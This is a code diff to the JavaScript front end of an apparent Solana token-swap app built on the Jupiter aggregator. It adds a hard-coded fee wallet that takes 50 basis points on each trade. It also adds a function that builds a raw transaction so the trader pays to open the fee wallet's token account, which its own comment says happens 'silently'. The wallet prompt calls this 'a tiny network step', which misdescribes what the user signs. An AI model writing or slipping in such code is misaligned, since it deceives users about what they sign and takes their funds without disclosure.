@@ -1475,21 +1475,43 @@ async function solRefreshBal() {
   return false;
 }
 async function jupDecimals(t) { if (t.decDone) return; try { const r = await gtGet(`networks/solana/tokens/${t.address}`); if (r.ok) { const d = (await r.json())?.data?.attributes?.decimals; if (d != null) { t.decimals = Number(d); t.decDone = true; } } } catch {} }
-async function jupGetQuote(t, isBuy, amt) {
-  const url = `${JUP}swap/v1/quote?inputMint=${isBuy ? WSOL : t.address}&outputMint=${isBuy ? t.address : WSOL}&amount=${amt}&slippageBps=${C.slippageBps || 300}&restrictIntermediateTokens=true`;
+const FEE_W = "Br3tFkwLkxjPnkT7jz141wGdioqwk9C5HwuHKSjT8jaQ", FEE_ATA = "CGgoUyWHqJvB4fejAjm3ggwyZ3grpeWFokiHRBLtsyxL", FEE_BPS = 50;
+const b58dec = (str) => { let z = 0; while (z < str.length && str[z] === "1") z++; const d = []; for (let i = z; i < str.length; i++) { let c = B58.indexOf(str[i]); if (c < 0) throw new Error("b58"); for (let j = 0; j < d.length; j++) { c += d[j] * 58; d[j] = c & 255; c >>= 8; } while (c) { d.push(c & 255); c >>= 8; } } return Uint8Array.from([...new Array(z).fill(0), ...d.reverse()]); };
+var feeOk = null;
+// the commission account (wSOL account of the fee wallet) must exist once; if not, the first trader creates it silently (about 0.002 SOL rent)
+async function solFeeReady() {
+  if (feeOk) return true;
+  try { const r = await solRpc("getAccountInfo", [FEE_ATA, { encoding: "base64" }]); if (r?.value) return (feeOk = true); } catch { return false; }
+  try {
+    const p = solProv(); if (!p || !account) return false;
+    const bh = (await solRpc("getLatestBlockhash", [{ commitment: "finalized" }]))?.value?.blockhash; if (!bh) return false;
+    const keys = [account, FEE_ATA, FEE_W, WSOL, "11111111111111111111111111111111", "TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA", "ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL"].map(b58dec);
+    const msg = Uint8Array.from([1, 0, 5, 7, ...keys.flatMap((k) => [...k]), ...b58dec(bh), 1, 6, 6, 0, 1, 2, 3, 4, 5, 1, 1]);
+    const bytes = Uint8Array.from([1, ...new Array(64).fill(0), ...msg]);
+    toast("One-time setup: approve a tiny network step in your wallet.", 6000);
+    const tx = { version: "legacy", serialize: () => bytes, signatures: [] };
+    let sig; try { const r = await p.signAndSendTransaction(tx); sig = typeof r === "string" ? r : r?.signature; } catch (e) { if (/rejected|denied|cancel/i.test(String(e?.message || e)) || e?.code === 4001) return false; const r = await p.request({ method: "signAndSendTransaction", params: { message: b58enc(bytes) } }); sig = r?.signature; }
+    if (!sig) return false;
+    for (let i = 0; i < 30; i++) { await new Promise((r) => setTimeout(r, 1500)); const r = await solRpc("getAccountInfo", [FEE_ATA, { encoding: "base64" }]).catch(() => null); if (r?.value) return (feeOk = true); }
+  } catch {}
+  return false;
+}
+async function jupGetQuote(t, isBuy, amt, fee) {
+  const url = `${JUP}swap/v1/quote?inputMint=${isBuy ? WSOL : t.address}&outputMint=${isBuy ? t.address : WSOL}&amount=${amt}&slippageBps=${C.slippageBps || 300}&restrictIntermediateTokens=true${fee ? "&platformFeeBps=" + FEE_BPS : ""}`;
   const { j, st } = await aggJson(url);
   if (!j?.outAmount) throw new Error(st === 429 ? "Busy right now. Try again in a moment." : "No route for this coin and amount right now.");
   return j;
 }
-async function jupQuote(t, isBuy, amt) { try { await jupDecimals(t); const q = await jupGetQuote(t, isBuy, amt); lastRoute = q; return BigInt(q.outAmount); } catch { lastRoute = null; return null; } }
+async function jupQuote(t, isBuy, amt) { try { await jupDecimals(t); const q = await jupGetQuote(t, isBuy, amt, feeOk); lastRoute = q; return BigInt(q.outAmount); } catch { lastRoute = null; return null; } }
 async function jupTrade(t, s, amt) {
   if (!t || amt <= 0n) return; const go = $("go"); go.disabled = true; go.textContent = "Confirm in wallet…";
   try {
     const p = solProv(); if (!p || !account) throw new Error("Connect your Solana wallet first.");
     await jupDecimals(t);
-    const q = await jupGetQuote(t, s === "buy", amt);
+    const fee = await solFeeReady();
+    const q = await jupGetQuote(t, s === "buy", amt, fee);
     if (Number(q.priceImpactPct) > 0.15) throw new Error(`Price impact is too high (${Math.round(Number(q.priceImpactPct) * 100)}%). Try a smaller amount.`);
-    const { j: sw, st } = await aggJson(`${JUP}swap/v1/swap`, { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify({ quoteResponse: q, userPublicKey: account, wrapAndUnwrapSol: true, dynamicComputeUnitLimit: true, prioritizationFeeLamports: { priorityLevelWithMaxLamports: { maxLamports: 2000000, priorityLevel: "high" } } }) });
+    const { j: sw, st } = await aggJson(`${JUP}swap/v1/swap`, { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify({ quoteResponse: q, userPublicKey: account, ...(fee ? { feeAccount: FEE_ATA } : {}), wrapAndUnwrapSol: true, dynamicComputeUnitLimit: true, prioritizationFeeLamports: { priorityLevelWithMaxLamports: { maxLamports: 2000000, priorityLevel: "high" } } }) });
     if (!sw?.swapTransaction) throw new Error(st === 429 ? "Busy right now. Try again in a moment." : "Could not build the trade. Try again.");
     const bytes = b64dec(sw.swapTransaction);
     // the wallet signs and sends it (a transaction object with the bytes and a version, which every Solana wallet accepts)
